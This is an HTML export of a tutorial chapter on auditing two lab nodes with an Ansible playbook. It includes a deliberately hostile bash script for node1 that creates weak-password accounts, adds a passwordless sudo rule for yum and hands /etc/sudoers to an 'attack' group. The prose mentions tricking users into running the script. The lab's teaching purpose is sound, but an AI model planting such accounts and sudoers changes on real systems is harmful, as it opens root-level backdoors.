@@ -1,0 +1,617 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Page 5.md</title>
+<meta http-equiv="Content-type" content="text/html;charset=UTF-8">
+
+<style>
+/* https://github.com/microsoft/vscode/blob/master/extensions/markdown-language-features/media/markdown.css */
+/*---------------------------------------------------------------------------------------------
+ *  Copyright (c) Microsoft Corporation. All rights reserved.
+ *  Licensed under the MIT License. See License.txt in the project root for license information.
+ *--------------------------------------------------------------------------------------------*/
+
+body {
+	font-family: var(--vscode-markdown-font-family, -apple-system, BlinkMacSystemFont, "Segoe WPC", "Segoe UI", "Ubuntu", "Droid Sans", sans-serif);
+	font-size: var(--vscode-markdown-font-size, 14px);
+	padding: 0 26px;
+	line-height: var(--vscode-markdown-line-height, 22px);
+	word-wrap: break-word;
+}
+
+#code-csp-warning {
+	position: fixed;
+	top: 0;
+	right: 0;
+	color: white;
+	margin: 16px;
+	text-align: center;
+	font-size: 12px;
+	font-family: sans-serif;
+	background-color:#444444;
+	cursor: pointer;
+	padding: 6px;
+	box-shadow: 1px 1px 1px rgba(0,0,0,.25);
+}
+
+#code-csp-warning:hover {
+	text-decoration: none;
+	background-color:#007acc;
+	box-shadow: 2px 2px 2px rgba(0,0,0,.25);
+}
+
+body.scrollBeyondLastLine {
+	margin-bottom: calc(100vh - 22px);
+}
+
+body.showEditorSelection .code-line {
+	position: relative;
+}
+
+body.showEditorSelection .code-active-line:before,
+body.showEditorSelection .code-line:hover:before {
+	content: "";
+	display: block;
+	position: absolute;
+	top: 0;
+	left: -12px;
+	height: 100%;
+}
+
+body.showEditorSelection li.code-active-line:before,
+body.showEditorSelection li.code-line:hover:before {
+	left: -30px;
+}
+
+.vscode-light.showEditorSelection .code-active-line:before {
+	border-left: 3px solid rgba(0, 0, 0, 0.15);
+}
+
+.vscode-light.showEditorSelection .code-line:hover:before {
+	border-left: 3px solid rgba(0, 0, 0, 0.40);
+}
+
+.vscode-light.showEditorSelection .code-line .code-line:hover:before {
+	border-left: none;
+}
+
+.vscode-dark.showEditorSelection .code-active-line:before {
+	border-left: 3px solid rgba(255, 255, 255, 0.4);
+}
+
+.vscode-dark.showEditorSelection .code-line:hover:before {
+	border-left: 3px solid rgba(255, 255, 255, 0.60);
+}
+
+.vscode-dark.showEditorSelection .code-line .code-line:hover:before {
+	border-left: none;
+}
+
+.vscode-high-contrast.showEditorSelection .code-active-line:before {
+	border-left: 3px solid rgba(255, 160, 0, 0.7);
+}
+
+.vscode-high-contrast.showEditorSelection .code-line:hover:before {
+	border-left: 3px solid rgba(255, 160, 0, 1);
+}
+
+.vscode-high-contrast.showEditorSelection .code-line .code-line:hover:before {
+	border-left: none;
+}
+
+img {
+	max-width: 100%;
+	max-height: 100%;
+}
+
+a {
+	text-decoration: none;
+}
+
+a:hover {
+	text-decoration: underline;
+}
+
+a:focus,
+input:focus,
+select:focus,
+textarea:focus {
+	outline: 1px solid -webkit-focus-ring-color;
+	outline-offset: -1px;
+}
+
+hr {
+	border: 0;
+	height: 2px;
+	border-bottom: 2px solid;
+}
+
+h1 {
+	padding-bottom: 0.3em;
+	line-height: 1.2;
+	border-bottom-width: 1px;
+	border-bottom-style: solid;
+}
+
+h1, h2, h3 {
+	font-weight: normal;
+}
+
+table {
+	border-collapse: collapse;
+}
+
+table > thead > tr > th {
+	text-align: left;
+	border-bottom: 1px solid;
+}
+
+table > thead > tr > th,
+table > thead > tr > td,
+table > tbody > tr > th,
+table > tbody > tr > td {
+	padding: 5px 10px;
+}
+
+table > tbody > tr + tr > td {
+	border-top: 1px solid;
+}
+
+blockquote {
+	margin: 0 7px 0 5px;
+	padding: 0 16px 0 10px;
+	border-left-width: 5px;
+	border-left-style: solid;
+}
+
+code {
+	font-family: Menlo, Monaco, Consolas, "Droid Sans Mono", "Courier New", monospace, "Droid Sans Fallback";
+	font-size: 1em;
+	line-height: 1.357em;
+}
+
+body.wordWrap pre {
+	white-space: pre-wrap;
+}
+
+pre:not(.hljs),
+pre.hljs code > div {
+	padding: 16px;
+	border-radius: 3px;
+	overflow: auto;
+}
+
+pre code {
+	color: var(--vscode-editor-foreground);
+	tab-size: 4;
+}
+
+/** Theming */
+
+.vscode-light pre {
+	background-color: rgba(220, 220, 220, 0.4);
+}
+
+.vscode-dark pre {
+	background-color: rgba(10, 10, 10, 0.4);
+}
+
+.vscode-high-contrast pre {
+	background-color: rgb(0, 0, 0);
+}
+
+.vscode-high-contrast h1 {
+	border-color: rgb(0, 0, 0);
+}
+
+.vscode-light table > thead > tr > th {
+	border-color: rgba(0, 0, 0, 0.69);
+}
+
+.vscode-dark table > thead > tr > th {
+	border-color: rgba(255, 255, 255, 0.69);
+}
+
+.vscode-light h1,
+.vscode-light hr,
+.vscode-light table > tbody > tr + tr > td {
+	border-color: rgba(0, 0, 0, 0.18);
+}
+
+.vscode-dark h1,
+.vscode-dark hr,
+.vscode-dark table > tbody > tr + tr > td {
+	border-color: rgba(255, 255, 255, 0.18);
+}
+
+</style>
+
+<style>
+/* Tomorrow Theme */
+/* http://jmblog.github.com/color-themes-for-google-code-highlightjs */
+/* Original theme - https://github.com/chriskempson/tomorrow-theme */
+
+/* Tomorrow Comment */
+.hljs-comment,
+.hljs-quote {
+	color: #8e908c;
+}
+
+/* Tomorrow Red */
+.hljs-variable,
+.hljs-template-variable,
+.hljs-tag,
+.hljs-name,
+.hljs-selector-id,
+.hljs-selector-class,
+.hljs-regexp,
+.hljs-deletion {
+	color: #c82829;
+}
+
+/* Tomorrow Orange */
+.hljs-number,
+.hljs-built_in,
+.hljs-builtin-name,
+.hljs-literal,
+.hljs-type,
+.hljs-params,
+.hljs-meta,
+.hljs-link {
+	color: #f5871f;
+}
+
+/* Tomorrow Yellow */
+.hljs-attribute {
+	color: #eab700;
+}
+
+/* Tomorrow Green */
+.hljs-string,
+.hljs-symbol,
+.hljs-bullet,
+.hljs-addition {
+	color: #718c00;
+}
+
+/* Tomorrow Blue */
+.hljs-title,
+.hljs-section {
+	color: #4271ae;
+}
+
+/* Tomorrow Purple */
+.hljs-keyword,
+.hljs-selector-tag {
+	color: #8959a8;
+}
+
+.hljs {
+	display: block;
+	overflow-x: auto;
+	color: #4d4d4c;
+	padding: 0.5em;
+}
+
+.hljs-emphasis {
+	font-style: italic;
+}
+
+.hljs-strong {
+	font-weight: bold;
+}
+</style>
+
+<style>
+/*
+ * Markdown PDF CSS
+ */
+
+ body {
+	font-family: -apple-system, BlinkMacSystemFont, "Segoe WPC", "Segoe UI", "Ubuntu", "Droid Sans", sans-serif, "Meiryo";
+	padding: 0 12px;
+}
+
+pre {
+	background-color: #f8f8f8;
+	border: 1px solid #cccccc;
+	border-radius: 3px;
+	overflow-x: auto;
+	white-space: pre-wrap;
+	overflow-wrap: break-word;
+}
+
+pre:not(.hljs) {
+	padding: 23px;
+	line-height: 19px;
+}
+
+blockquote {
+	background: rgba(127, 127, 127, 0.1);
+	border-color: rgba(0, 122, 204, 0.5);
+}
+
+.emoji {
+	height: 1.4em;
+}
+
+code {
+	font-size: 14px;
+	line-height: 19px;
+}
+
+/* for inline code */
+:not(pre):not(.hljs) > code {
+	color: #C9AE75; /* Change the old color so it seems less like an error */
+	font-size: inherit;
+}
+
+/* Page Break : use <div class="page"/> to insert page break
+-------------------------------------------------------- */
+.page {
+	page-break-after: always;
+}
+
+</style>
+
+<script src="https://unpkg.com/mermaid/dist/mermaid.min.js"></script>
+</head>
+<body>
+  <script>
+    mermaid.initialize({
+      startOnLoad: true,
+      theme: document.body.classList.contains('vscode-dark') || document.body.classList.contains('vscode-high-contrast')
+          ? 'dark'
+          : 'default'
+    });
+  </script>
+<p><a name = "Pg5"></a></p>
+<h1 id="chapter-5---cybersecurity-use-case"><strong>Chapter 5</strong> - Cybersecurity use case</h1>
+<p>In this chapter, we will be working with a 3-node infrastructure, a master node with Ansible Engine and 2 worker nodes, one of the worker node will be working as an attacker and the other worker node will be working as the victim, both nodes will be administrated by Ansible. Our main goal is to use Ansible to determine trough an audit any suspicious action in the nodes.</p>
+<h2 id="51-ansible-ping-job">5.1 Ansible Ping Job</h2>
+<p>Our first task is to SSH into the Ansible Engine and verify connectivy and correctness from the Ansible to the nodes with the following command.</p>
+<pre class="hljs"><code><div>$ ansible all -m ping
+</div></code></pre>
+
+<h2 id="52-ansible-describing-audit-playbook">5.2 Describing an Ansible Audit Playbook</h2>
+<p>The Ansible Audit Playbook will have two goals. First, it will be used to obtain a baseline to understand the initial configuration of the nodes, in our case, only 2 nodes. However the Audit Playbook can be easily implemented for multiple nodes within a datacenter. Second, the Ansible Audit Playbook will be use to Audit the nodes and obtain a report, that can be used to compare with our initial baseline. Our Audit Playbook is taking into consideration the following aspects</p>
+<ul>
+<li>System data acquisition (type of OS, CPU model, CPU Speed, CPU cores, Physical Memory, Used physical memory, etc.)</li>
+<li>Users and groups acquisition (List of users created after Linux installation, list of users with sudo access, groups, groups with sudo access, etc.)</li>
+<li>Storage data acquisition (Installed Physical Disks, partition, and available disk space, filesystem, etc)</li>
+<li>Networking data acquisition (Network devices, routing table, open ports, established SSH connections, daemon logs, active system services, etc)</li>
+</ul>
+<h2 id="53-creating-ansible-audit-playbook">5.3 Ansible Audit Playbook</h2>
+<p>Create an audit.yaml file and copy the exemplary Ansible Audit Playbook there</p>
+
+<pre class="hljs"><code><div>
+---
+- name: Audit
+  user: ansibledevops
+  hosts: node1
+  become: yes
+  tasks:
+    - name: Hostname
+      shell:
+        hostname
+      register: hostname
+    - debug:
+        msg: "{{hostname.stdout}}"
+
+    - name: Today's date and time
+      shell:
+        date
+      register: date
+    - debug:
+        msg: "{{date.stdout}}"
+
+    - name: Operating System Information
+      shell:
+        cat /etc/os-release
+      register: os_info
+    - debug:
+        msg: "{{os_info.stdout_lines}}"
+
+    - name: System Uptime
+      shell:
+        uptime
+      register: uptime
+    - debug:
+        msg: "{{uptime.stdout}}"
+    - name: CPU Model
+      shell:
+        cat /proc/cpuinfo | grep name | cut -d':' -f2
+      register: cpumodel
+    - debug:
+        msg: "{{cpumodel.stdout}}"
+
+    - name: CPU Speed
+      shell:
+        cat /proc/cpuinfo | grep MHz | cut -d':' -f2
+      register: cpuspeed
+    - debug:
+        msg: "{{cpuspeed.stdout}}"
+
+    - name: CPU Cores
+      shell:
+        cat /proc/cpuinfo | grep cores | cut -d':' -f2
+      register: cpucores
+    - debug:
+        msg: "{{cpucores.stdout}}"
+
+    - name: Total Physicall Memory
+      shell:
+        free -m | grep Mem | tr -s ' ' | cut -d ' ' -f2
+      register: totalmemory
+    - debug:
+        msg: "{{totalmemory.stdout}}"
+    - name: Used Physicall Memory
+      shell:
+        free -m | grep Mem | tr -s ' ' | cut -d ' ' -f3
+      register: usedmemory
+    - debug:
+        msg: "{{usedmemory.stdout}}"
+
+    - name: List of users created after Linux installation
+      shell:
+        " awk -F: '($3>999 && $3<65534) {print $1}' /etc/passwd "
+      register: userslist
+    - debug:
+        msg: "{{userslist.stdout}}"
+
+    - name: List of users with Sudo access
+      shell:
+        " sudo grep '^sudo:.*$' /etc/group | cut -d: -f4 "
+      register: usersWithSudoAccess
+    - debug:
+        msg: "{{usersWithSudoAccess.stdout}}"
+
+    - name: Groups information
+      shell:
+        " awk -F: '($3>999 && $3<65534) {print $1 $3 $4}' /etc/group "
+      register: GroupsInformation
+    - debug:
+        msg: "{{GroupsInformation.stdout}}"
+
+    - name: Groups in Sudoers
+      shell:
+        " sudo cat /etc/sudoers | awk '{print $1}' | grep % "
+      register: GroupsInSudoers
+    - debug:
+        msg: "{{GroupsInSudoers.stdout}}"
+
+    - name: Information on the installed physical disks on a system
+      shell:
+        " sudo fdisk -l | head -2 | grep Disk "
+      register: installedPhysicalDisks
+    - debug:
+        msg: "{{installedPhysicalDisks.stdout}}"
+
+    - name: Information on the installed physical partitions on a system
+      shell:
+        sudo fdisk -l | tail -8 | awk '/dev/ { print $1 " " $5 " " $7 }'
+      register: installedPhysicalPartitions
+    - debug:
+        msg: "{{installedPhysicalPartitions.stdout}}"
+
+    - name: Information on the available free disk space on a system
+      shell:
+        sudo df -h | awk '{if ($1 != "Filesystem" && $1 != "none") print $1 " " $5}'
+      register: availableFreeDiskSpace
+    - debug:
+        msg: "{{availableFreeDiskSpace.stdout}}"
+
+    - name: IP Addresses
+      shell:
+        " ifconfig | grep broadcast | tr -s ' ' | cut -d' ' -f3 "
+      register: IPAddresses
+    - debug:
+        msg: "{{IPAddresses.stdout}}"
+    - name: IP Routing Table
+      shell:
+        route
+      register: IPRoutingTable
+    - debug:
+        msg: "{{IPRoutingTable.stdout}}"
+
+    - name: Install Nmap
+      yum:
+        name:
+          - nmap
+        state: latest
+
+    - name: Scanning Open Ports
+      shell:
+        nmap -sT -p- 127.0.0.1 | sed 1,4d
+      register: ScanningOpenPorts
+    - debug:
+        msg: "{{ScanningOpenPorts.stdout}}"
+
+    - name: Audit Established SSH connections
+      shell:
+        sudo lsof -i -n -P | grep sshd | grep IPv4 | grep ESTABLISHED
+      register: AuditSSHConnections
+    - debug:
+        msg: "{{AuditSSHConnections.stdout}}"
+
+    - name: Audit Daemons logs
+      shell:
+        sudo aureport -ts this-month -te now --summary -i | grep failed
+      register: AuditDaemonsLogs
+    - debug:
+        msg: "{{AuditDaemonsLogs.stdout}}"
+
+    - name: List System services
+      shell:
+        sudo systemctl list-units --type=service | grep running
+      register: ListSystemServices
+    - debug:
+        msg: "{{ListSystemServices.stdout}}"
+
+</div></code></pre>
+
+<p>Now that we have created a playbook, lets observe the different functionalities of Ansible to test this playbook.</p>
+<h3 id="531-syntax-checking">5.3.1 Syntax Checking and Dry-running Playbook</h3>
+<p>As with any other Ansible playbook you can verifying that everything on the playbook is correctly coded and dry run the playbook without making the actual changes to the system.</p>
+
+<pre class="hljs"><code><div>$ ansible-playbook --syntax-check audit.yaml -i inventory
+$ ansible-playbook -C audit.yaml -i inventory
+</div></code></pre>
+
+
+<h3 id="532-executing-a-playbook">5.3.2 Executing a Playbook to obtain nodes baselines</h3>
+<p>By executing the following command we are going to gather nodes' information that needs to be preserved as an initial baseline and used later for comparission once the Playbook is executed again.</p>
+<pre class="hljs"><code><div>ansible-playbook audit.yaml -i inventory
+</div></code></pre>
+
+<h3 id="54-cybersecurity-scenario">5.4 Cybersecurity scenario</h3>
+<p>Our small infrastructure has purposely 2 nodes. First, we are going to make node1 vulnerable by executing a script that will:
+<ul>
+<li>Create different user accounts</li>
+<li>Create a group named <i>attack</i> and make new users part of it.</li>
+<li>Assign to the new group all the permission in the system so users who belong to that group will be able to execute <i>sudo</i> commands.</li>
+<li>Collect internal data into a file.</li>
+<li>Move the collected data to node2.</li>
+</ul>
+
+On the other hand, node2 is going to receive the collected data from node1. Let's see first the bash script that needs to be executed in node1. Of course there are multiple methods to trick users in node1 to download and execute the script, we are going to do it manually.</p> 
+
+<pre class="hljs"><code><div>
+#!/bin/bash
+###################FEDORA FAMILY#######################
+#Script to be executed in a EC2 instance
+#Creating user accounts
+#input file requires 2 columns: username and password
+file="users.txt"
+sudo groupadd attack
+while read user password ;
+do
+        echo Creating $user
+        sudo adduser $user
+        sudo usermod -aG attack $user
+        echo $password | sudo passwd --stdin $user
+        sleep 1
+done < "$file"
+
+# Allow the attack group execute the yum command
+echo "%attack  ALL=(ALL) NOPASSWD: /usr/bin/yum" | sudo EDITOR='tee -a' visudo
+sudo chown :attack /etc/sudoers
+
+#Install and start additional services
+sudo yum install httpd -y
+sudo systemctl start httpd
+sudo yum install vsftpd -y
+sudo systemctl start vsftpd
+</div></code></pre>
+
+<p>The users.txt file will contain two columns separated by and empty space, the first column will specify the username and the second one will specify the password. Below is and example of the file. </p>
+
+<pre class="hljs"><code><div>
+$ cat users.txt
+user1 1234
+user2 123456
+user3 qwerty
+</div></code></pre>
+
+</body>
+</html>
